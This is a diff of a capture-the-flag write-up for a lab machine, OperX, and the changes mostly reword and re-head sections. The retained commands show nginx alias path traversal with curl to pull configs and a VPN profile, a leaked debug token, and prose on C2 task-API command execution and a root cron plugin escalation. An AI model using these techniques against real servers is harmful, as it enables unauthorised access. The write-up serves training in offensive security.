@@ -1,10 +1,10 @@
-## The box
+![cover](images/operx/cover.jpg)
+
+## Overview
 
 OperX is a two stage machine: a NetWatch DoH box with an nginx alias traversal entry, and behind it a WireGuard pivot into an internal network running the OperX C2 teamserver. The chain is alias traversal into config disclosure, a stolen operator VPN profile, a slow scan through nested tunnels, and a C2 task API that runs commands as the red-op user. Root is a world writable plugin directory that a root cron executes every minute.
 
-## Alias traversal into the DoH config
-
-The nginx config has a trailing slash location/alias mismatch. The relative form of the traversal works while the absolute form does not:
+## Recon and foothold: alias traversal into the DoH config
 
 ```bash
 $ nmap -Pn -p- --min-rate 2000 -T4 10.10.102.214
@@ -15,9 +15,9 @@ $ curl -sk --path-as-is "https://10.10.102.214/metrics../config/doh-server.conf"
 $ curl -sk --path-as-is "https://10.10.102.214/metrics../vpn/operator1.conf" -o operator1.conf
 ```
 
-The config discloses the DoH setup and, more importantly, a WireGuard operator profile. The gotcha: /metrics../opt/doh-server/x 404s while /metrics../config/doh-server.conf works, because the traversal is relative to the alias parent.
+The nginx config has a trailing slash location/alias mismatch. The relative form of the traversal works while the absolute form does not, because the traversal is relative to the alias parent. The config discloses the DoH setup and, more importantly, a WireGuard operator profile.
 
-## The WireGuard pivot
+## Enumeration: the WireGuard pivot
 
 Bringing the stolen profile up puts you inside 10.250.40.0/24 as 10.250.40.2. The internal .1 runs the OperX C2 teamserver. Nested WireGuard tunnels eat high rate scan packets, so the C2 port only appears at slow scan speeds:
 
@@ -32,7 +32,7 @@ $ curl -s http://10.250.40.1:40056/debug/sessions
 eabe886c94dad8b2ed49914400019bfa669d551090f67fbc53bbed8fc3cdeb23
 ```
 
-## RCE through the C2 task API
+## Foothold: RCE through the C2 task API
 
 The teamserver is a Flask app running as root. The debug endpoint leaks the beacon token, and the task API runs a command on session 1:
 
@@ -50,7 +50,7 @@ red-op@op-jumpbox:~$ cat user.txt
 nestcon{operx_user_7684af15c1c1}
 ```
 
-## Root, the plugin cron
+## Privilege escalation: the plugin cron
 
 /opt/teamserver/plugins/ is world writable, and root's crontab executes every *.py in it each minute via /opt/teamserver/scripts/run_plugins.py, an importlib exec_module loop. Dropping a plugin that reads the root flag is the whole privesc:
 
